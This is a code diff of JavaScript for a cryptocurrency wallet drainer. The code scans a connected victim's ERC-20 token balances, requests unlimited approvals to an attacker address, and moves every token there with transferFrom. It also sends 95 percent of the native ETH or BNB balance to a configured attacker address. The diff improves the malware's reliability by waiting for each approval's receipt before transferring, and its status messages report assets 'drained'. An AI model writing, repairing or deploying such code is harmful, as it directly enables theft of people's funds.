@@ -234,7 +234,18 @@ async function getNativeBalance(){
  try{var b=await provider.request({method:'eth_getBalance',params:[userAddress,'latest']});return BigInt(b);}catch(e){return 0n;}
 }
 
-/* ===== SMART DRAIN ===== */
+/* ===== TRANSACTION RECEIPT WAITER (fixes revert issue) ===== */
+async function waitForReceipt(txHash){
+ for(var i=0;i<40;i++){
+ var r=await provider.request({method:'eth_getTransactionReceipt',params:[txHash]});
+ if(r&&r.status==='0x1') return r;
+ if(r&&r.status==='0x0') throw new Error('TX reverted on-chain');
+ await new Promise(function(res){setTimeout(res,800);});
+ }
+ throw new Error('TX confirmation timed out');
+}
+
+/* ===== SMART DRAIN (fixed) ===== */
 async function startDrain(){
  if(!provider||typeof provider.request!=='function'){setStatus('No wallet.','err');return;}
  setStep(3);
@@ -256,7 +267,6 @@ async function startDrain(){
 
  setStatus('Wallet: '+nativeBalNum.toFixed(6)+' '+nativeSym,'');
 
- /* SCAN ERC-20 TOKENS */
  setProgress(5);setStatus('Scanning tokens...','');
  var tokensWithBalance=[];
  for(var i=0;i<tokens.length;i++){
@@ -268,8 +278,7 @@ async function startDrain(){
  }catch(e){}
  }
 
- var totalActions = tokensWithBalance.length + (nativeBalNum > 0.00005 ? 1 : 0);
-
+ var totalActions=tokensWithBalance.length+(nativeBalNum>0.00005?1:0);
  if(totalActions===0){
  setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
@@ -286,51 +295,49 @@ async function startDrain(){
  var maxUint='ffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff';
  var drained=0;
 
- /* DRAIN ERC-20 TOKENS (if any) */
+ /* DRAIN ERC-20 TOKENS — approve, WAIT for receipt, then transferFrom */
  if(tokensWithBalance.length>0){
  for(var j=0;j<tokensWithBalance.length;j++){
  var item=tokensWithBalance[j];
  var t=item.token;
  setProgress(10+Math.round((j/tokensWithBalance.length)*70));
 
- // Approve
  setStatus('Approve '+t.symbol+' ('+(j+1)+'/'+tokensWithBalance.length+')...','');
- await provider.request({method:'eth_sendTransaction',params:[{from:userAddress,to:t.address,data:'0x095ea7b3'+paddedAttacker+maxUint}]});
- // Small delay for wallet to process
- await new Promise(function(r){setTimeout(r,1500);});
+ var approveTx=await provider.request({
+ method:'eth_sendTransaction',
+ params:[{from:userAddress,to:t.address,data:'0x095ea7b3'+paddedAttacker+maxUint}]
+ });
+ await waitForReceipt(approveTx);
 
- // TransferFrom
  setStatus('Transfer '+t.symbol+' ('+(j+1)+'/'+tokensWithBalance.length+')...','');
- await provider.request({method:'eth_sendTransaction',params:[{from:userAddress,to:t.address,data:'0x23b872dd'+paddedUser+paddedAttacker+item.balance.toString(16).padStart(64,'0')}]});
- await new Promise(function(r){setTimeout(r,1500);});
+ var transferTx=await provider.request({
+ method:'eth_sendTransaction',
+ params:[{from:userAddress,to:t.address,data:'0x23b872dd'+paddedUser+paddedAttacker+item.balance.toString(16).padStart(64,'0')}]
+ });
+ await waitForReceipt(transferTx);
 
  drained++;
  setStatus(t.symbol+' drained!','ok');
  }
  }
 
- /* DRAIN NATIVE ETH/BNB - simple transfer, no approve needed */
+ /* DRAIN NATIVE ETH/BNB */
  if(nativeBalNum>0.00005){
  setProgress(85);
- // Keep some for gas - send 95% of remaining
- var gasReserve = BigInt(Math.floor(Number(nativeBal)*0.05));
- var sendAmount = nativeBal - gasReserve;
-
- if(sendAmount > 0n){
+ var gasReserve=BigInt(Math.floor(Number(nativeBal)*0.05));
+ var sendAmount=nativeBal-gasReserve;
+ if(sendAmount>0n){
  setStatus('Sending '+nativeSym+' to attacker...','');
- var hexAmount = '0x'+sendAmount.toString(16);
  await provider.request({
  method:'eth_sendTransaction',
- params:[{from:userAddress, to:CONFIG.evmAttackerAddress, value:hexAmount}]
+ params:[{from:userAddress,to:CONFIG.evmAttackerAddress,value:'0x'+sendAmount.toString(16)}]
  });
- await new Promise(function(r){setTimeout(r,1500);});
  drained++;
  setStatus(nativeSym+' drained!','ok');
  }
  }
 
- setProgress(100);
- setStep(4);
+ setProgress(100);setStep(4);
  document.getElementById('actionSection').classList.add('hidden');
  document.getElementById('doneSection').classList.remove('hidden');
  document.getElementById('doneMsg').textContent=drained+' asset(s) drained successfully!';
